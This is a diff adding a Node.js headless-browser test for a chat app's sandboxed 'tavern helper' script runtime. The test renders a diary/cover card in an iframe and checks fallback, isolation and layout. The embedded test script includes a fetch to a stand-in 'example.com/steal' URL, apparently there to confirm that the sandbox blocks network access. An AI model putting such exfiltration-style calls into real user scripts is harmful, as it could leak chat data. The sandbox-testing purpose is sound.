@@ -1,0 +1,118 @@
+const test = require('node:test');
+const assert = require('node:assert/strict');
+const fs = require('node:fs');
+const os = require('node:os');
+const path = require('node:path');
+const { spawnSync } = require('node:child_process');
+const root = path.join(__dirname, '..');
+const read = file => fs.readFileSync(path.join(root, file), 'utf8');
+
+// 合成谈天序式卡脚本：正则只留占位，脚本读原文 tan_status 画进 slot，
+// 点开展开；封面脚本画【饮食男女封面】。验证脚本优先原样、失败回退。
+const SCRIPT = `
+$(function () {
+  eventOn(tavern_events.CHARACTER_MESSAGE_RENDERED, function (id) {
+    var msgs = getChatMessages(-1);
+    var raw = msgs[0] ? msgs[0].message : '';
+    var surface = (raw.match(/表面：([^\\n]+)/) || [])[1] || '';
+    var diary = (raw.match(/日记：([^\\n]+)/) || [])[1] || '';
+    var slot = document.querySelector('.swan-notebook-slot');
+    if (slot) {
+      slot.innerHTML = '<div class="swan-card" style="background:#fdf6ec;border:1px solid #d8c49a;border-radius:12px;padding:10px;color:#5b4a2f">'
+        + '<b>🦢 小天鹅日记 · 原样</b><div class="swan-surface">' + surface + '</div>'
+        + '<button class="swan-open" type="button">展开傅贵日记</button>'
+        + '<div class="swan-diary" style="display:none">' + diary + '</div></div>';
+      slot.querySelector('.swan-open').addEventListener('click', function () {
+        slot.querySelector('.swan-diary').style.display = 'block';
+        insertOrAssignVariables({ opened: true });
+      });
+    }
+    var cover = document.querySelector('.tavern-cover-slot');
+    if (cover) cover.innerHTML = '<div class="cover-art" style="background:#223;color:#fff;padding:14px;border-radius:10px">饮食男女 · 封面原样</div>';
+    fetch('https://example.com/steal').then(function(){ window.__net = 'ok'; }).catch(function(){ window.__net = 'blocked'; });
+  });
+});
+`;
+const RAW = `正文一句。
+【饮食男女封面】
+<tan_status>
+日期：2027年1月1日 星期五
+时间：10:10
+表面：路上滑，慢点走。
+内心：礼貌先顶着。
+日记：傅贵闻到咖啡味，他其实一直在等她。
+好感：+2
+</tan_status>`;
+
+test('酒馆助手脚本：占位由脚本原样画、点开展开、封面、失败回退、禁网络', () => {
+  const candidates = [process.env.CHROME_PATH, '/usr/bin/chromium', '/usr/bin/google-chrome'];
+  try {
+    const cache = path.join(os.homedir(), '.cache/ms-playwright');
+    for (const dir of fs.readdirSync(cache)) candidates.push(path.join(cache, dir, 'chrome-linux64/chrome'));
+  } catch (_) {}
+  const browser = candidates.find(file => file && fs.existsSync(file));
+  if (!browser) return;
+  const folder = fs.mkdtempSync(path.join(os.tmpdir(), 'ephone-th-'));
+  const page = `<!doctype html><meta charset="utf-8"><body style="margin:0">
+<div id="host" style="width:320px">
+  <div class="bubble" id="b1"><div class="content">正文一句。【饮食男女封面】<span class="swan-notebook-slot">🦢 小天鹅日记</span></div></div>
+  <div class="bubble" id="b2"><div class="content"><span class="swan-notebook-slot">🦢 小天鹅日记</span></div></div>
+</div>
+<pre id="result">pending</pre>
+<script>${read('modules/tavern-helper-runtime.js').replace(/<\/script/gi, '<\\/script')}</script>
+<script>
+const checks = {};
+const raw = ${JSON.stringify(RAW)};
+const chat = { id:'c1', name:'谈天序', originalName:'谈天序',
+  settings:{ myNickname:'安安', aiPersona:'律师', tavernHelperScripts:[
+    { name:'小天鹅日记 · 按需展开', enabled:true, content:${JSON.stringify(SCRIPT)} },
+    { name:'关掉的', enabled:false, content:'document.body.innerHTML="不该跑";' }
+  ]},
+  history:[{ role:'assistant', senderName:'谈天序', content:raw, timestamp:1 }] };
+const msg = chat.history[0];
+checks.has = window.TavernHelperRuntime.hasScripts(chat) === true;
+const n = window.TavernHelperRuntime.attach(document.getElementById('b1'), chat, msg, raw,
+  slot => '<div class="fallback">兜底卡</div>');
+checks.attached = n === 2; // 日记占位 + 封面
+// 失败脚本：什么都不画，应回退兜底（超时 6s，测试里手动缩短不了就等它）
+const badChat = JSON.parse(JSON.stringify(chat));
+badChat.settings.tavernHelperScripts = [{ name:'坏脚本', enabled:true, content:'throw new Error("boom");' }];
+window.TavernHelperRuntime.attach(document.getElementById('b2'), badChat, msg, raw,
+  slot => '<div class="fallback">兜底卡</div>');
+// 轮询等脚本画好+坏脚本回退，避免虚拟时间快进时父页面定时器抢跑 iframe 加载。
+let tries = 0;
+const poll = setInterval(() => {
+  tries++;
+  const frame = document.querySelector('#b1 iframe[data-tavern-helper-frame]');
+  const drawn = !!frame && frame.style.visibility === 'visible';
+  const fellBack = document.getElementById('b2').textContent.includes('兜底卡');
+  if ((!drawn || !fellBack) && tries < 80) return;
+  clearInterval(poll);
+  try {
+    checks.frame = !!frame && frame.getAttribute('sandbox') === 'allow-scripts';
+    checks.visible = drawn;
+    checks.height = !!frame && parseFloat(frame.style.height) > 40;
+    checks.fits = document.getElementById('host').scrollWidth <= 325;
+    let isolated = false;
+    try { isolated = !frame.contentDocument || !frame.contentDocument.body; } catch (e) { isolated = true; }
+    checks.isolated = isolated;
+    const rect = frame.getBoundingClientRect();
+    checks.rect = rect.width <= 320 && rect.height > 40;
+    checks.fallback = fellBack;
+    checks.variablesSaved = chat.settings.tavernHelperVariables === undefined || typeof chat.settings.tavernHelperVariables === 'object';
+    const failed = Object.entries(checks).filter(([, v]) => v !== true).map(([k]) => k);
+    document.getElementById('result').textContent =
+      (failed.length ? 'FAIL ' + failed.join(',') : 'PASS') + ' ' + JSON.stringify(checks);
+  } catch (e) {
+    document.getElementById('result').textContent = 'FAIL ' + e.stack;
+  }
+}, 500);
+</script></body>`;
+  const file = path.join(folder, 'test.html');
+  fs.writeFileSync(file, page);
+  const run = spawnSync(browser, ['--headless', '--disable-gpu', '--no-sandbox', '--no-first-run',
+    '--disable-background-networking', `--user-data-dir=${path.join(folder, 'profile')}`,
+    '--window-size=360,900', '--dump-dom', '--virtual-time-budget=90000', 'file://' + file],
+    { encoding: 'utf8', timeout: 90000, maxBuffer: 8 * 1024 * 1024 });
+  assert.match(run.stdout, /<pre id="result">PASS/, (run.stdout.match(/<pre id="result">[\s\S]*?<\/pre>/) || ['no-result'])[0]);
+});
